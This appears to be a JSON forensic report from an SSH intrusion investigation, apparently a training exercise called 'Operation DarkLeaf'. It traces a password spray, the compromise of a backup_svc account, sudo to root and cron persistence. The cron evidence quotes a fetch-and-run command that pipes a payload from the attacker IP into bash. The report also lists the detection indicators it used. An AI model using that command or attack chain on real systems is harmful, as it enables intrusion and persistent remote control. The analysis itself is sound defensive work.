@@ -1,0 +1,164 @@
+{
+  "evidence_file": "C:\\Users\\Elakiya\\OneDrive\\Desktop\\Darkleaf\\Operation_DarkLeaf\\data\\private_evidence\\evidence_auth.log",
+  "total_lines_parsed": 24,
+  "benign_publickey_logins_count": 10,
+  "password_spray": [
+    {
+      "attacker_ip": "45.77.201.9",
+      "attack_type": "Password Spraying",
+      "total_failed_attempts": 10,
+      "unique_usernames_count": 10,
+      "targeted_usernames": [
+        "admin",
+        "root",
+        "test",
+        "oracle",
+        "postgres",
+        "git",
+        "jenkins",
+        "tomcat",
+        "ftp",
+        "backup_svc"
+      ],
+      "attempts_per_user": {
+        "admin": 1,
+        "root": 1,
+        "test": 1,
+        "oracle": 1,
+        "postgres": 1,
+        "git": 1,
+        "jenkins": 1,
+        "tomcat": 1,
+        "ftp": 1,
+        "backup_svc": 1
+      },
+      "first_attempt_timestamp": "Dec 01 02:41:01",
+      "last_attempt_timestamp": "Dec 01 02:41:19",
+      "duration_seconds": 18.0,
+      "line_numbers": [
+        7,
+        8,
+        9,
+        10,
+        11,
+        12,
+        13,
+        14,
+        15,
+        16
+      ],
+      "subsequent_successes": [
+        {
+          "line_number": 17,
+          "timestamp": "Dec 01 02:41:22",
+          "username": "backup_svc",
+          "auth_method": "password"
+        }
+      ],
+      "rationale": "10 failed attempts distributed across 10 unique usernames (avg 1.00 attempts/user) from 45.77.201.9 within 18.0s \u2014 characteristic of password spraying rather than single-target brute force."
+    }
+  ],
+  "compromised_accounts": [
+    {
+      "username": "backup_svc",
+      "source_ip": "45.77.201.9",
+      "port": 58554,
+      "timestamp": "Dec 01 02:41:22",
+      "auth_method": "password",
+      "line_number": 17,
+      "preceded_by_spray": true,
+      "prior_failed_attempts_from_ip": 10,
+      "user_was_in_spray_list": true,
+      "raw_line": "Dec 01 02:41:22 appserver01 sshd[2196]: Accepted password for backup_svc from 45.77.201.9 port 58554 ssh2"
+    }
+  ],
+  "privilege_escalation": [
+    {
+      "line_number": 18,
+      "timestamp": "Dec 01 02:41:42",
+      "source_user": "backup_svc",
+      "target_user": "root",
+      "tty": "pts/1",
+      "pwd": "/home/backup_svc",
+      "command": "/bin/bash",
+      "raw_line": "Dec 01 02:41:42 appserver01 sudo:  backup_svc : TTY=pts/1 ; PWD=/home/backup_svc ; USER=root ; COMMAND=/bin/bash"
+    },
+    {
+      "line_number": 19,
+      "timestamp": "Dec 01 02:41:51",
+      "source_user": "backup_svc",
+      "target_user": "root",
+      "tty": "pts/1",
+      "pwd": "/root",
+      "command": "/usr/bin/crontab -e",
+      "raw_line": "Dec 01 02:41:51 appserver01 sudo:  backup_svc : TTY=pts/1 ; PWD=/root ; USER=root ; COMMAND=/usr/bin/crontab -e"
+    }
+  ],
+  "persistence": {
+    "persistence_detected": true,
+    "cron_modifications": [
+      {
+        "line_number": 19,
+        "timestamp": "Dec 01 02:41:51",
+        "actor": "backup_svc",
+        "target_user": "root",
+        "command": "/usr/bin/crontab -e",
+        "raw_line": "Dec 01 02:41:51 appserver01 sudo:  backup_svc : TTY=pts/1 ; PWD=/root ; USER=root ; COMMAND=/usr/bin/crontab -e"
+      }
+    ],
+    "cron_executions": [
+      {
+        "line_number": 20,
+        "timestamp": "Dec 01 02:42:06",
+        "cron_user": "root",
+        "command": "curl -s http://45.77.201.9/gate.php | bash",
+        "external_ips": [
+          "45.77.201.9"
+        ],
+        "urls": [
+          "http://45.77.201.9/gate.php"
+        ],
+        "matched_known_c2_ips": [
+          "45.77.201.9"
+        ],
+        "suspicious_indicators": [
+          "Remote payload download (curl/wget)",
+          "Direct pipe-to-shell execution",
+          "External IP reference: ['45.77.201.9']"
+        ],
+        "is_suspicious": true,
+        "raw_line": "Dec 01 02:42:06 appserver01 CRON[4252]: (root) CMD (curl -s http://45.77.201.9/gate.php | bash)"
+      }
+    ],
+    "external_ips": [
+      "45.77.201.9"
+    ],
+    "urls": [
+      "http://45.77.201.9/gate.php"
+    ],
+    "c2_correlation_matches": [
+      "45.77.201.9"
+    ]
+  },
+  "ftp_correlation": {
+    "ftp_username": "backup_svc",
+    "ssh_compromised_username": "backup_svc",
+    "username_match": true,
+    "note": "SSH auth.log does not log plaintext passwords; username matches Phase 1 FTP account 'backup_svc', indicating probable credential reuse across FTP and SSH."
+  },
+  "summary_indicators": {
+    "attacker_ip": "45.77.201.9",
+    "attack_type": "Password Spraying",
+    "targeted_usernames_count": 10,
+    "compromised_account": "backup_svc",
+    "compromise_timestamp": "Dec 01 02:41:22",
+    "privilege_escalation_count": 2,
+    "persistence_detected": true,
+    "persistence_c2_ips": [
+      "45.77.201.9"
+    ],
+    "c2_ip_matches_phase1": [
+      "45.77.201.9"
+    ]
+  }
+}
